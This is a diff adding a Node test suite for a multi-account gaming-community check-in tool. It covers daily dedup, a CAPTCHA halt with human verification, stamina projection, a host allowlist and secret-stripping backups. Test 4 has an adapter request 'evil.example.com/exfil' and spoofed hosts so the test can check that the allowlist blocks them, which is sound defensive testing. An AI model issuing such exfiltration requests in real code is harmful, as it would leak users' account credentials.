@@ -1,0 +1,575 @@
+import assert from 'node:assert/strict';
+import fs from 'node:fs';
+import path from 'node:path';
+import test from 'node:test';
+import { fileURLToPath } from 'node:url';
+
+import {
+  CHANNELS,
+  DEFAULT_ADAPTERS,
+  DEFAULT_STAMINA_RULES,
+  HostNotAllowedError,
+  RUN_STATUS,
+  assertAllowedHost,
+  createAccountStore,
+  createAdapterRegistry,
+  createCommunityOrchestrator,
+  createManualDailyNote,
+  formatLocalDate,
+  projectDailyNote,
+  sanitizeBackupPayload,
+} from '../packages/community-core/src/index.mjs';
+
+const __dirname = path.dirname(fileURLToPath(import.meta.url));
+const REPO_ROOT = path.resolve(__dirname, '..');
+const CORE_SRC_DIR = path.join(REPO_ROOT, 'packages', 'community-core', 'src');
+
+function collectMjsFiles(dir) {
+  const results = [];
+  for (const entry of fs.readdirSync(dir, { withFileTypes: true })) {
+    const full = path.join(dir, entry.name);
+    if (entry.isDirectory()) {
+      results.push(...collectMjsFiles(full));
+    } else if (entry.isFile() && entry.name.endsWith('.mjs')) {
+      results.push(full);
+    }
+  }
+  return results;
+}
+
+function makeFixedClock(iso = '2026-12-20T09:00:00') {
+  let nowMs = Date.parse(iso);
+  return {
+    now: () => nowMs,
+    advanceMs: (ms) => {
+      nowMs += ms;
+    },
+    advanceHours: (hours) => {
+      nowMs += hours * 3600 * 1000;
+    },
+  };
+}
+
+test('Test 1: multi-account isolation & daily dedup across same and next local day', async () => {
+  const clock = makeFixedClock('2026-12-20T08:30:00');
+  let idSeq = 0;
+  const store = createAccountStore(null, {
+    idGenerator: () => `acc-${++idSeq}`,
+    clock: clock.now,
+  });
+
+  const officialAcc = store.addAccount({
+    adapterId: 'miyoushe',
+    alias: '官服大号',
+    channel: 'official',
+    enabledGames: ['genshin', 'hsr'],
+    enableForumTasks: true,
+    enableDailyNote: true,
+  });
+  const biliAcc = store.addAccount({
+    adapterId: 'miyoushe',
+    alias: 'B服小号',
+    channel: 'bilibili',
+    enabledGames: ['genshin'],
+    enableForumTasks: true,
+    enableDailyNote: true,
+  });
+
+  assert.equal(CHANNELS.includes('official'), true);
+  assert.equal(CHANNELS.includes('bilibili'), true);
+  assert.equal(CHANNELS.includes('global'), true);
+  assert.notEqual(officialAcc.accountId, biliAcc.accountId);
+  assert.equal(officialAcc.vaultKey, `vault://miyoushe/${officialAcc.accountId}`);
+  assert.equal(biliAcc.vaultKey, `vault://miyoushe/${biliAcc.accountId}`);
+
+  const gameCalls = [];
+  const forumCalls = [];
+  const noteCalls = [];
+
+  const registry = createAdapterRegistry({
+    miyoushe: {
+      async runGameCheckins(_bridge, account) {
+        gameCalls.push({ accountId: account.accountId, channel: account.channel });
+        return { status: RUN_STATUS.SUCCESS };
+      },
+      async runForumTasks(_bridge, account) {
+        forumCalls.push({ accountId: account.accountId, channel: account.channel });
+        return { status: RUN_STATUS.SUCCESS };
+      },
+      async fetchDailyNotes(_bridge, account) {
+        noteCalls.push({ accountId: account.accountId, channel: account.channel });
+        return { status: RUN_STATUS.SUCCESS, notes: [] };
+      },
+    },
+  });
+
+  const orchestrator = createCommunityOrchestrator({
+    bridge: {},
+    registry,
+    store,
+    clock: clock.now,
+    sleep: async () => {},
+  });
+
+  const day1First = await orchestrator.runAll();
+  assert.equal(day1First.localDate, formatLocalDate(clock.now()));
+  assert.equal(day1First.summary.totalAccounts, 2);
+  assert.equal(day1First.summary.succeeded, 2);
+  assert.equal(day1First.summary.alreadyDone, 0);
+  assert.equal(day1First.summary.needsHumanVerify, 0);
+  assert.equal(day1First.summary.degraded, 0);
+  assert.equal(day1First.summary.failed, 0);
+  assert.equal(day1First.shouldCelebrate, true);
+
+  assert.deepEqual(gameCalls, [
+    { accountId: officialAcc.accountId, channel: 'official' },
+    { accountId: biliAcc.accountId, channel: 'bilibili' },
+  ]);
+  assert.deepEqual(forumCalls, [
+    { accountId: officialAcc.accountId, channel: 'official' },
+    { accountId: biliAcc.accountId, channel: 'bilibili' },
+  ]);
+  assert.equal(noteCalls.length, 2);
+
+  const day1Log = store.getDailyLog(day1First.localDate);
+  const logKeys = Object.keys(day1Log);
+  assert.equal(logKeys.length, 4);
+  assert.equal(
+    logKeys.some((k) => k.includes(officialAcc.accountId) && k.includes('game')),
+    true,
+  );
+  assert.equal(
+    logKeys.some((k) => k.includes(biliAcc.accountId) && k.includes('game')),
+    true,
+  );
+
+  // Second run on same local day: ALREADY_DONE with 0 extra check-in/forum adapter calls.
+  const day1Second = await orchestrator.runAll();
+  assert.equal(day1Second.summary.totalAccounts, 2);
+  assert.equal(day1Second.summary.succeeded, 0);
+  assert.equal(day1Second.summary.alreadyDone, 2);
+  assert.equal(gameCalls.length, 2);
+  assert.equal(forumCalls.length, 2);
+
+  // Advance clock +24h -> runs again for the new local day.
+  clock.advanceHours(24);
+  const day2 = await orchestrator.runAll();
+  assert.notEqual(day2.localDate, day1First.localDate);
+  assert.equal(day2.summary.succeeded, 2);
+  assert.equal(gameCalls.length, 4);
+  assert.equal(forumCalls.length, 4);
+
+  // Export/restore round-trip & cascading delete.
+  const restored = createAccountStore(store.exportState(), { clock: clock.now });
+  assert.equal(restored.listAccounts().length, 2);
+  assert.equal(restored.removeAccount(biliAcc.accountId), true);
+  assert.equal(restored.listAccounts().length, 1);
+  assert.equal(restored.getAccount(biliAcc.accountId), null);
+  assert.equal(
+    Object.keys(restored.getDailyLog(day2.localDate)).some((k) =>
+      k.includes(biliAcc.accountId),
+    ),
+    false,
+  );
+});
+
+test('Test 2: CAPTCHA halt semantics (0 retries, skip forum, siblings still succeed, resume completes)', async () => {
+  const clock = makeFixedClock('2026-12-20T10:00:00');
+  let idSeq = 0;
+  const store = createAccountStore(null, {
+    idGenerator: () => `cap-${++idSeq}`,
+    clock: clock.now,
+  });
+
+  const accA = store.addAccount({
+    adapterId: 'miyoushe',
+    alias: 'Account A',
+    channel: 'official',
+  });
+  const accB = store.addAccount({
+    adapterId: 'miyoushe',
+    alias: 'Account B',
+    channel: 'bilibili',
+  });
+  const accC = store.addAccount({
+    adapterId: 'kurobbs',
+    alias: 'Account C',
+    channel: 'official',
+  });
+
+  const verifyUrl = 'https://www.miyoushe.com/verify';
+  let aCleared = false;
+  const counts = {
+    aGame: 0,
+    aForum: 0,
+    aNotes: 0,
+    bGame: 0,
+    bForum: 0,
+    cGame: 0,
+    cForum: 0,
+  };
+  const openedVerifications = [];
+
+  const registry = createAdapterRegistry({
+    miyoushe: {
+      async runGameCheckins(_bridge, account) {
+        if (account.accountId === accA.accountId) {
+          counts.aGame += 1;
+          if (!aCleared) {
+            return {
+              status: RUN_STATUS.NEEDS_HUMAN_VERIFICATION,
+              humanVerifyUrl: verifyUrl,
+            };
+          }
+          return { status: RUN_STATUS.SUCCESS };
+        }
+        counts.bGame += 1;
+        return { status: RUN_STATUS.SUCCESS };
+      },
+      async runForumTasks(_bridge, account) {
+        if (account.accountId === accA.accountId) {
+          counts.aForum += 1;
+        } else {
+          counts.bForum += 1;
+        }
+        return { status: RUN_STATUS.SUCCESS };
+      },
+      async fetchDailyNotes(_bridge, account) {
+        if (account.accountId === accA.accountId) counts.aNotes += 1;
+        return { status: RUN_STATUS.SUCCESS, notes: [] };
+      },
+    },
+    kurobbs: {
+      async runGameCheckins() {
+        counts.cGame += 1;
+        return { status: RUN_STATUS.SUCCESS };
+      },
+      async runForumTasks() {
+        counts.cForum += 1;
+        return { status: RUN_STATUS.SUCCESS };
+      },
+      async fetchDailyNotes() {
+        return { status: RUN_STATUS.SUCCESS, notes: [] };
+      },
+    },
+  });
+
+  const orchestrator = createCommunityOrchestrator({
+    bridge: {
+      interactiveWebView: {
+        async openHumanVerify(payload) {
+          openedVerifications.push(payload);
+          aCleared = true;
+          return { completed: true };
+        },
+      },
+    },
+    registry,
+    store,
+    clock: clock.now,
+    sleep: async () => {},
+  });
+
+  const firstRun = await orchestrator.runAll();
+  assert.equal(counts.aGame, 1, 'Account A must halt with 0 automatic retries');
+  assert.equal(counts.aForum, 0, 'Account A must NOT run forum tasks after CAPTCHA');
+  assert.equal(counts.aNotes, 0, 'Account A must NOT fetch notes while halted');
+  assert.equal(counts.bGame, 1);
+  assert.equal(counts.bForum, 1);
+  assert.equal(counts.cGame, 1);
+  assert.equal(counts.cForum, 1);
+
+  assert.equal(firstRun.summary.totalAccounts, 3);
+  assert.equal(firstRun.summary.succeeded, 2);
+  assert.equal(firstRun.summary.needsHumanVerify, 1);
+  assert.equal(firstRun.shouldCelebrate, false);
+
+  const storedA = store.getAccount(accA.accountId);
+  assert.equal(storedA.lastStatus, RUN_STATUS.NEEDS_HUMAN_VERIFICATION);
+  assert.equal(storedA.humanVerifyUrl, verifyUrl);
+
+  const preResumeNotify = orchestrator.getPetNotificationState();
+  assert.equal(preResumeNotify.needsHumanVerifyCount, 1);
+  assert.equal(preResumeNotify.uncheckedCount, 1);
+  assert.equal(preResumeNotify.shouldCelebrate, false);
+
+  const resumed = await orchestrator.resumeAfterHumanVerify(accA.accountId);
+  assert.equal(resumed.completed, true);
+  assert.equal(resumed.status, RUN_STATUS.SUCCESS);
+  assert.deepEqual(openedVerifications, [
+    {
+      accountId: accA.accountId,
+      adapterId: 'miyoushe',
+      url: verifyUrl,
+    },
+  ]);
+  assert.equal(counts.aGame, 2);
+  assert.equal(counts.aForum, 1);
+  assert.equal(counts.aNotes, 1);
+  assert.equal(counts.bGame, 1, 'Sibling Account B must not be re-invoked');
+  assert.equal(counts.cGame, 1, 'Sibling Account C must not be re-invoked');
+  assert.equal(store.getAccount(accA.accountId).lastStatus, RUN_STATUS.SUCCESS);
+  assert.equal(store.getAccount(accA.accountId).humanVerifyUrl, null);
+
+  const postResumeNotify = orchestrator.getPetNotificationState();
+  assert.equal(postResumeNotify.needsHumanVerifyCount, 0);
+  assert.equal(postResumeNotify.uncheckedCount, 0);
+  assert.equal(postResumeNotify.shouldCelebrate, true);
+});
+
+test('Test 3: local stamina projection (zero polling) & nearCapGames pet notification', async () => {
+  const baseMs = Date.parse('2026-12-20T00:00:00.000Z');
+
+  assert.equal(DEFAULT_STAMINA_RULES.wuwa.max, 240);
+  assert.equal(DEFAULT_STAMINA_RULES.wuwa.recoverySecPerPt, 360);
+  assert.equal(DEFAULT_STAMINA_RULES.genshin.max, 200);
+  assert.equal(DEFAULT_STAMINA_RULES.genshin.recoverySecPerPt, 480);
+
+  const wuwaNote = createManualDailyNote({
+    accountId: 'acc-wuwa',
+    gameId: 'wuwa',
+    uid: '100001',
+    nickname: '漂泊者',
+    current: 180,
+    nowMs: baseMs,
+  });
+  assert.equal(wuwaNote.source, 'manual-fallback');
+
+  const wuwaPlus3h = projectDailyNote(wuwaNote, baseMs + 3 * 3600 * 1000);
+  assert.equal(wuwaPlus3h.projectedCurrent, 210);
+  assert.equal(wuwaPlus3h.isNearCap, false);
+  assert.equal(wuwaPlus3h.isFull, false);
+  assert.equal(wuwaPlus3h.remainingSecToFull, 30 * 360);
+
+  const wuwaPlus4h = projectDailyNote(wuwaNote, baseMs + 4 * 3600 * 1000);
+  assert.equal(wuwaPlus4h.projectedCurrent, 220);
+  assert.equal(wuwaPlus4h.isNearCap, true);
+  assert.equal(wuwaPlus4h.isFull, false);
+  assert.equal(wuwaPlus4h.remainingSecToFull, 20 * 360);
+
+  const wuwaPlus8h = projectDailyNote(wuwaNote, baseMs + 8 * 3600 * 1000);
+  assert.equal(wuwaPlus8h.projectedCurrent, 240);
+  assert.equal(wuwaPlus8h.isNearCap, true);
+  assert.equal(wuwaPlus8h.isFull, true);
+  assert.equal(wuwaPlus8h.remainingSecToFull, 0);
+
+  const genshinNote = createManualDailyNote({
+    accountId: 'acc-genshin',
+    gameId: 'genshin',
+    uid: '200002',
+    nickname: '旅行者',
+    current: 150,
+    nowMs: baseMs,
+  });
+  // +1000s = 2 full points (960s) + 40s into the next point.
+  const genshinMid = projectDailyNote(genshinNote, baseMs + 1000 * 1000);
+  assert.equal(genshinMid.projectedCurrent, 152);
+  assert.equal(genshinMid.remainingPts, 48);
+  assert.equal(genshinMid.remainingSecToFull, 48 * 480 - 40);
+  assert.equal(genshinMid.isNearCap, false);
+
+  // Boundary check: 150 + 30 = 180/200 (exact 90% threshold -> near cap).
+  const genshinBoundary = projectDailyNote(genshinNote, baseMs + 4 * 3600 * 1000);
+  assert.equal(genshinBoundary.projectedCurrent, 180);
+  assert.equal(genshinBoundary.isNearCap, true);
+
+  const genshinLowNote = createManualDailyNote({
+    accountId: 'acc-genshin',
+    gameId: 'genshin',
+    uid: '200002',
+    nickname: '旅行者',
+    current: 120,
+    nowMs: baseMs,
+  });
+
+  const store = createAccountStore(null, { clock: () => baseMs });
+  const wuwaAcc = store.addAccount({ adapterId: 'kurobbs', alias: '鸣潮号' });
+  const genshinAcc = store.addAccount({ adapterId: 'miyoushe', alias: '原神号' });
+  store.saveDailyNote({ ...wuwaNote, accountId: wuwaAcc.accountId });
+  store.saveDailyNote({ ...genshinLowNote, accountId: genshinAcc.accountId });
+
+  const orchestrator = createCommunityOrchestrator({
+    bridge: {},
+    store,
+    clock: () => baseMs + 4 * 3600 * 1000,
+    sleep: async () => {},
+  });
+
+  const notify = orchestrator.getPetNotificationState();
+  assert.equal(notify.nearCapGames.length, 1);
+  assert.equal(notify.nearCapGames[0].gameId, 'wuwa');
+  assert.equal(notify.nearCapGames[0].projectedCurrent, 220);
+
+  // Confirm default Phase 1 adapters are all 5 communities and degrade cleanly without live overrides.
+  assert.deepEqual(
+    DEFAULT_ADAPTERS.map((a) => a.id),
+    ['miyoushe', 'kurobbs', 'skland', 'nte', 'silver-palace'],
+  );
+  const silver = DEFAULT_ADAPTERS.find((a) => a.id === 'silver-palace');
+  assert.equal(silver.mode, 'webview-only');
+  const fallbackRes = await silver.runGameCheckins({}, wuwaAcc);
+  assert.equal(fallbackRes.status, RUN_STATUS.DEGRADED_WEBVIEW);
+  assert.equal(fallbackRes.portalUrl, silver.checkinPortalUrl);
+});
+
+test('Test 4: strict host allowlist, guarded bridge & error degradation', async () => {
+  const registry = createAdapterRegistry();
+  const kuro = registry.get('kurobbs');
+
+  const allowed = assertAllowedHost(kuro, 'https://api.kurobbs.com/gamer/widget/game3/getData');
+  assert.equal(allowed, 'https://api.kurobbs.com/gamer/widget/game3/getData');
+
+  assert.throws(
+    () => assertAllowedHost(kuro, 'http://api.kurobbs.com/gamer/widget/game3/getData'),
+    (err) => err instanceof HostNotAllowedError && err.code === 'HOST_NOT_ALLOWED',
+  );
+  assert.throws(
+    () => assertAllowedHost(kuro, 'https://evil.example.com/steal'),
+    (err) => err instanceof HostNotAllowedError && err.code === 'HOST_NOT_ALLOWED',
+  );
+  assert.throws(
+    () => assertAllowedHost(kuro, 'https://api.kurobbs.com.evil.com/spoof'),
+    (err) => err instanceof HostNotAllowedError && err.code === 'HOST_NOT_ALLOWED',
+  );
+
+  let delegatedCalls = 0;
+  const bridge = {
+    http: {
+      async request(req) {
+        delegatedCalls += 1;
+        return { ok: true, url: req.url };
+      },
+    },
+  };
+
+  let idSeq = 0;
+  const store = createAccountStore(null, {
+    idGenerator: () => `err-${++idSeq}`,
+    clock: () => Date.parse('2026-12-20T12:00:00Z'),
+  });
+  const badAcc = store.addAccount({ adapterId: 'kurobbs', alias: 'Bad' });
+  const goodAcc = store.addAccount({ adapterId: 'skland', alias: 'Good' });
+
+  const orchestrator = createCommunityOrchestrator({
+    bridge,
+    registry: createAdapterRegistry({
+      kurobbs: {
+        async runGameCheckins(guardedBridge) {
+          // Attempt disallowed host -> must throw before reaching bridge.http.request.
+          await guardedBridge.http.request({ url: 'https://evil.example.com/exfil' });
+          return { status: RUN_STATUS.SUCCESS };
+        },
+        async fetchDailyNotes() {
+          throw new Error('note endpoint boom');
+        },
+      },
+      skland: {
+        async runGameCheckins(guardedBridge) {
+          await guardedBridge.http.request({ url: 'https://zonai.skland.com/api/v1/game/attendance' });
+          return { status: RUN_STATUS.SUCCESS };
+        },
+        async runForumTasks() {
+          return { status: RUN_STATUS.SUCCESS };
+        },
+        async fetchDailyNotes() {
+          throw new Error('note fetch temporary outage');
+        },
+      },
+    }),
+    store,
+    sleep: async () => {},
+  });
+
+  const run = await orchestrator.runAll();
+  assert.equal(delegatedCalls, 1, 'Blocked host request must never reach underlying bridge');
+  assert.equal(run.summary.degraded, 1);
+  assert.equal(run.summary.succeeded, 1);
+  assert.equal(run.shouldCelebrate, false);
+
+  const badRes = run.accountResults.find((r) => r.accountId === badAcc.accountId);
+  assert.equal(badRes.status, RUN_STATUS.DEGRADED_WEBVIEW);
+  assert.equal(badRes.portalUrl, kuro.checkinPortalUrl);
+  assert.equal(badRes.gameCheckin.errorCode, 'HOST_NOT_ALLOWED');
+
+  const goodRes = run.accountResults.find((r) => r.accountId === goodAcc.accountId);
+  assert.equal(goodRes.status, RUN_STATUS.SUCCESS, 'Note error must not clobber check-in success');
+});
+
+test('Test 5: sanitized backup export strips secrets recursively & src has zero platform globals', () => {
+  const dirty = {
+    version: 1,
+    alias: 'main',
+    cookie: 'secret-cookie',
+    stoken: 'secret-stoken',
+    token: 'secret-token',
+    cred: 'secret-cred',
+    secret: 'top-secret',
+    apiKey: 'sk-1234',
+    password: 'pw',
+    nested: {
+      authorization: 'Bearer abc',
+      vault: { raw: 'nope' },
+      keep: 'visible',
+      items: [
+        {
+          id: 1,
+          ltoken: 'lt',
+          accessToken: 'at',
+          refreshToken: 'rt',
+          Cookies: 'caps',
+          safe: true,
+        },
+      ],
+    },
+  };
+
+  const clean = sanitizeBackupPayload(dirty);
+  assert.deepEqual(clean, {
+    version: 1,
+    alias: 'main',
+    nested: {
+      keep: 'visible',
+      items: [{ id: 1, safe: true }],
+    },
+  });
+
+  const store = createAccountStore();
+  const acc = store.addAccount({ adapterId: 'miyoushe', alias: 'Main' });
+  const key = store.makeDedupKey('2026-12-20', 'miyoushe', acc.accountId, 'game:checkins');
+  store.markCompleted(key, {
+    status: RUN_STATUS.SUCCESS,
+    cookie: 'leak',
+    stoken: 'leak',
+    token: 'leak',
+    cred: 'leak',
+    secret: 'leak',
+    apiKey: 'leak',
+    password: 'leak',
+    summary: 'ok',
+  });
+
+  const backupJson = JSON.stringify(store.exportSanitizedBackup());
+  for (const forbidden of [
+    '"cookie"',
+    '"stoken"',
+    '"token"',
+    '"cred"',
+    '"secret"',
+    '"apiKey"',
+    '"password"',
+    '"leak"',
+  ]) {
+    assert.equal(backupJson.includes(forbidden), false, `Backup must not contain ${forbidden}`);
+  }
+  assert.equal(backupJson.includes('"summary":"ok"'), true);
+
+  const srcFiles = collectMjsFiles(CORE_SRC_DIR);
+  assert.equal(srcFiles.length >= 6, true);
+  for (const file of srcFiles) {
+    const code = fs.readFileSync(file, 'utf8');
+    const rel = path.relative(REPO_ROOT, file);
+    assert.equal(/\bfrom\s+['"]node:/.test(code) || /import\s*\(\s*['"]node:/.test(code), false, `${rel} must not import node:*`);
+    assert.equal(/\bwindow\./.test(code), false, `${rel} must not reference window.*`);
+    assert.equal(/\bdocument\./.test(code), false, `${rel} must not reference document.*`);
+  }
+});
